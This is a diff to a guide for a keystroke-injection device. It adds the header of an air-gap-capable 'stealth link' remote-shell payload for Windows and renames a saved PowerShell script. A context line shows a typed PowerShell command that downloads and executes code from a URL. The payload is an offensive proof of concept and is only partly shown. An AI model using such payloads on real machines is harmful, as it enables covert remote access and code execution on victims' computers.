@@ -172,9 +172,17 @@ STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;HIDXShell
 ```
 
 ## 7. Embedding into an Air-Gap-Ready Payload
-Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. This will save `win-hidexfil.ps1` to the `%USERPROFILE%` directory.
+Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. This will save `win-hidshell.ps1` to the `%USERPROFILE%` directory.
 
 ```
+REM       HIDX_Stealth_Link_Remote_Access_PoC_Airgapped
+REM       Version 1.0
+REM       OS: Windows
+REM       Author: Wasabi
+REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
+
+REM       HID based remote shell, executed directly in powershell.
+
 DUCKY_LANG us
 FUNCTION WIN_WRITEFILE()
 DELAY 1000
